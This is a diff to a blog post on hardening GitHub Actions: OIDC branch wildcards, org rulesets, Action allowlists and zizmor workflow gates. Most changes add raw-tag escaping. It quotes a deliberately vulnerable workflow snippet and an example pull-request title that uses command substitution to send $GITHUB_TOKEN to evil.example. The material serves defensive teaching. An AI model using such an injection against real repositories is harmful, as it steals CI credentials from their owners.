@@ -17,12 +17,12 @@ faqs:
   - question: "Why are 'owner/*' wildcards dangerous in GitHub Actions allowed_actions settings?"
     answer: "Allowlisting 'third-party-owner/*' in github_actions_organization_permissions trusts every past, present, and future repository in that owner's GitHub account or organization — including abandoned side projects, experimental forks, or unmaintained repos. Always pin explicit 'owner/action@*' patterns (or 'owner/monorepo/*@*' for multi-action monorepos) audited against active repositories."
   - question: "What is zizmor and what does it catch in GitHub Actions workflows?"
-    answer: "zizmor is a fast, static security analysis tool for GitHub Actions YAML files. Running zizmor in CI on every pull request catches template/expression injection (${{ github.event.issue.title }} inside a shell run: block), dangerous pull_request_target checkouts, overly broad GITHUB_TOKEN permissions, credential leakage via actions/checkout persist-credentials, and cache-poisoning patterns before the workflow is merged."
+    answer: "zizmor is a fast, static security analysis tool for GitHub Actions YAML files. Running zizmor in CI on every pull request catches template/expression injection (untrusted github.event.issue.title expressions inside a shell run: block), dangerous pull_request_target checkouts, overly broad GITHUB_TOKEN permissions, credential leakage via actions/checkout persist-credentials, and cache-poisoning patterns before the workflow is merged."
 ---
 
 In [our guide to GitHub Actions OIDC and Terraform state security](/blog/github-actions-oidc-job-workflow-ref-terraform-state-blast-radius/), we showed why standard branch-pinned OIDC (`sub = repo:org/repo:ref:refs/heads/main`) should be upgraded with custom `job_workflow_ref` subject claims.
 
-Even after teams adopt OIDC federation, four GitHub organization and workflow governance gaps frequently leave the CI/CD control plane exposed: a single-character wildcard bug in OIDC branch matching, repository-by-repository branch protection drift, overly broad third-party Action allowlists, and unvalidated `${{ ... }}` expression interpolations in workflow YAML files.
+Even after teams adopt OIDC federation, four GitHub organization and workflow governance gaps frequently leave the CI/CD control plane exposed: a single-character wildcard bug in OIDC branch matching, repository-by-repository branch protection drift, overly broad third-party Action allowlists, and unvalidated {% raw %}`${{ ... }}`{% endraw %} expression interpolations in workflow YAML files.
 
 Here is the anatomy of the **`refs/heads/main*` branch-prefix wildcard bug**, followed by a complete OpenTofu reference configuration for **organization-wide GitHub Rulesets**, explicit **`owner/action@*` Action allowlists**, and automated **[`zizmor`](https://woodruffw.github.io/zizmor/)** static workflow security gates.
 
@@ -31,7 +31,7 @@ Here is the anatomy of the **`refs/heads/main*` branch-prefix wildcard bug**, fo
 - **Never put a wildcard `*` directly after a branch name (`refs/heads/main*`).** In AWS IAM `StringLike`, `repo:acme/app:ref:refs/heads/main*` matches `refs/heads/main-exploit`—allowing any developer to push an unreviewed branch prefixed with `main-` and assume your production IAM role without merging a PR!
 - **Enforce branch governance once per org with `github_organization_ruleset`.** Target `~DEFAULT_BRANCH` at the organization level with `require_last_push_approval = true`, `dismiss_stale_reviews_on_push = true`, `require_code_owner_review = true`, `allowed_merge_methods = ["squash"]`, and `do_not_enforce_on_create = true`.
 - **Replace third-party `owner/*` Action wildcards with explicit `owner/action@*` patterns.** Audit your organization's active repositories (commits in the last 60 days), allowlist only the exact actions they use, and set org-wide `default_workflow_permissions = "read"`.
-- **Gate `.github/workflows/**` PRs with `CODEOWNERS` + `zizmor`.** Catch `pull_request_target` pwn requests, `${{ ... }}` shell template injections, and `persist-credentials` leaks in CI before they ever reach `main`.
+- **Gate `.github/workflows/**` PRs with `CODEOWNERS` + `zizmor`.** Catch `pull_request_target` pwn requests, {% raw %}`${{ ... }}`{% endraw %} shell template injections, and `persist-credentials` leaks in CI before they ever reach `main`.
 {: .key-takeaways}
 
 ---
@@ -194,16 +194,18 @@ To build `local.allowed_action_patterns` without breaking developers:
 
 Even with `CODEOWNERS` and an explicit action allowlist, a human reviewer can miss a subtle GitHub Actions expression-injection vulnerability during a busy afternoon code review:
 
+{% raw %}
 ```yaml
 # VULNERABLE: untrusted PR title/body is expanded directly by GitHub before Bash parses the script!
 - name: Log PR title
   run: |
     echo "Validating PR: ${{ github.event.pull_request.title }}"
 ```
+{% endraw %}
 
-If an external user opens a PR titled `feat: $(curl -s https://evil.example/exfil?t=$GITHUB_TOKEN)`, Bash executes the command substitution during the workflow run. (The safe pattern is passing `${{ github.event.pull_request.title }}` through an `env:` variable and referencing `"$PR_TITLE"` inside `run:`).
+If an external user opens a PR titled `feat: $(curl -s https://evil.example/exfil?t=$GITHUB_TOKEN)`, Bash executes the command substitution during the workflow run. (The safe pattern is passing {% raw %}`${{ github.event.pull_request.title }}`{% endraw %} through an `env:` variable and referencing `"$PR_TITLE"` inside `run:`).
 
-Rather than relying on human eyes to catch every `${{ ... }}` interpolation or `pull_request_target` checkout trap, we added a dedicated **Workflow Security Gate** (`.github/workflows/workflow-security-gate.yml`) powered by **[`zizmor`](https://woodruffw.github.io/zizmor/)**:
+Rather than relying on human eyes to catch every {% raw %}`${{ ... }}`{% endraw %} interpolation or `pull_request_target` checkout trap, we added a dedicated **Workflow Security Gate** (`.github/workflows/workflow-security-gate.yml`) powered by **[`zizmor`](https://woodruffw.github.io/zizmor/)**:
 
 ```yaml
 name: Workflow Security Gate
@@ -234,7 +236,7 @@ jobs:
 ```
 
 In under 5 seconds on every PR touching `.github/workflows/**`, `zizmor` flags:
-1. **`template-injection`:** Untrusted `${{ github.event.* }}` contexts interpolated directly into `run:` or `script:` blocks.
+1. **`template-injection`:** Untrusted {% raw %}`${{ github.event.* }}`{% endraw %} contexts interpolated directly into `run:` or `script:` blocks.
 2. **`dangerous-triggers`:** `pull_request_target` or `workflow_run` workflows that check out untrusted PR head commits with access to secrets or write tokens.
 3. **`artipacked`:** `actions/checkout` steps missing `persist-credentials: false` when followed by artifact upload steps (which can leak `.git/config` credentials into downloadable build artifacts).
 4. **`excessive-permissions`:** Workflows requesting broad top-level write permissions instead of job-scoped read-only tokens.
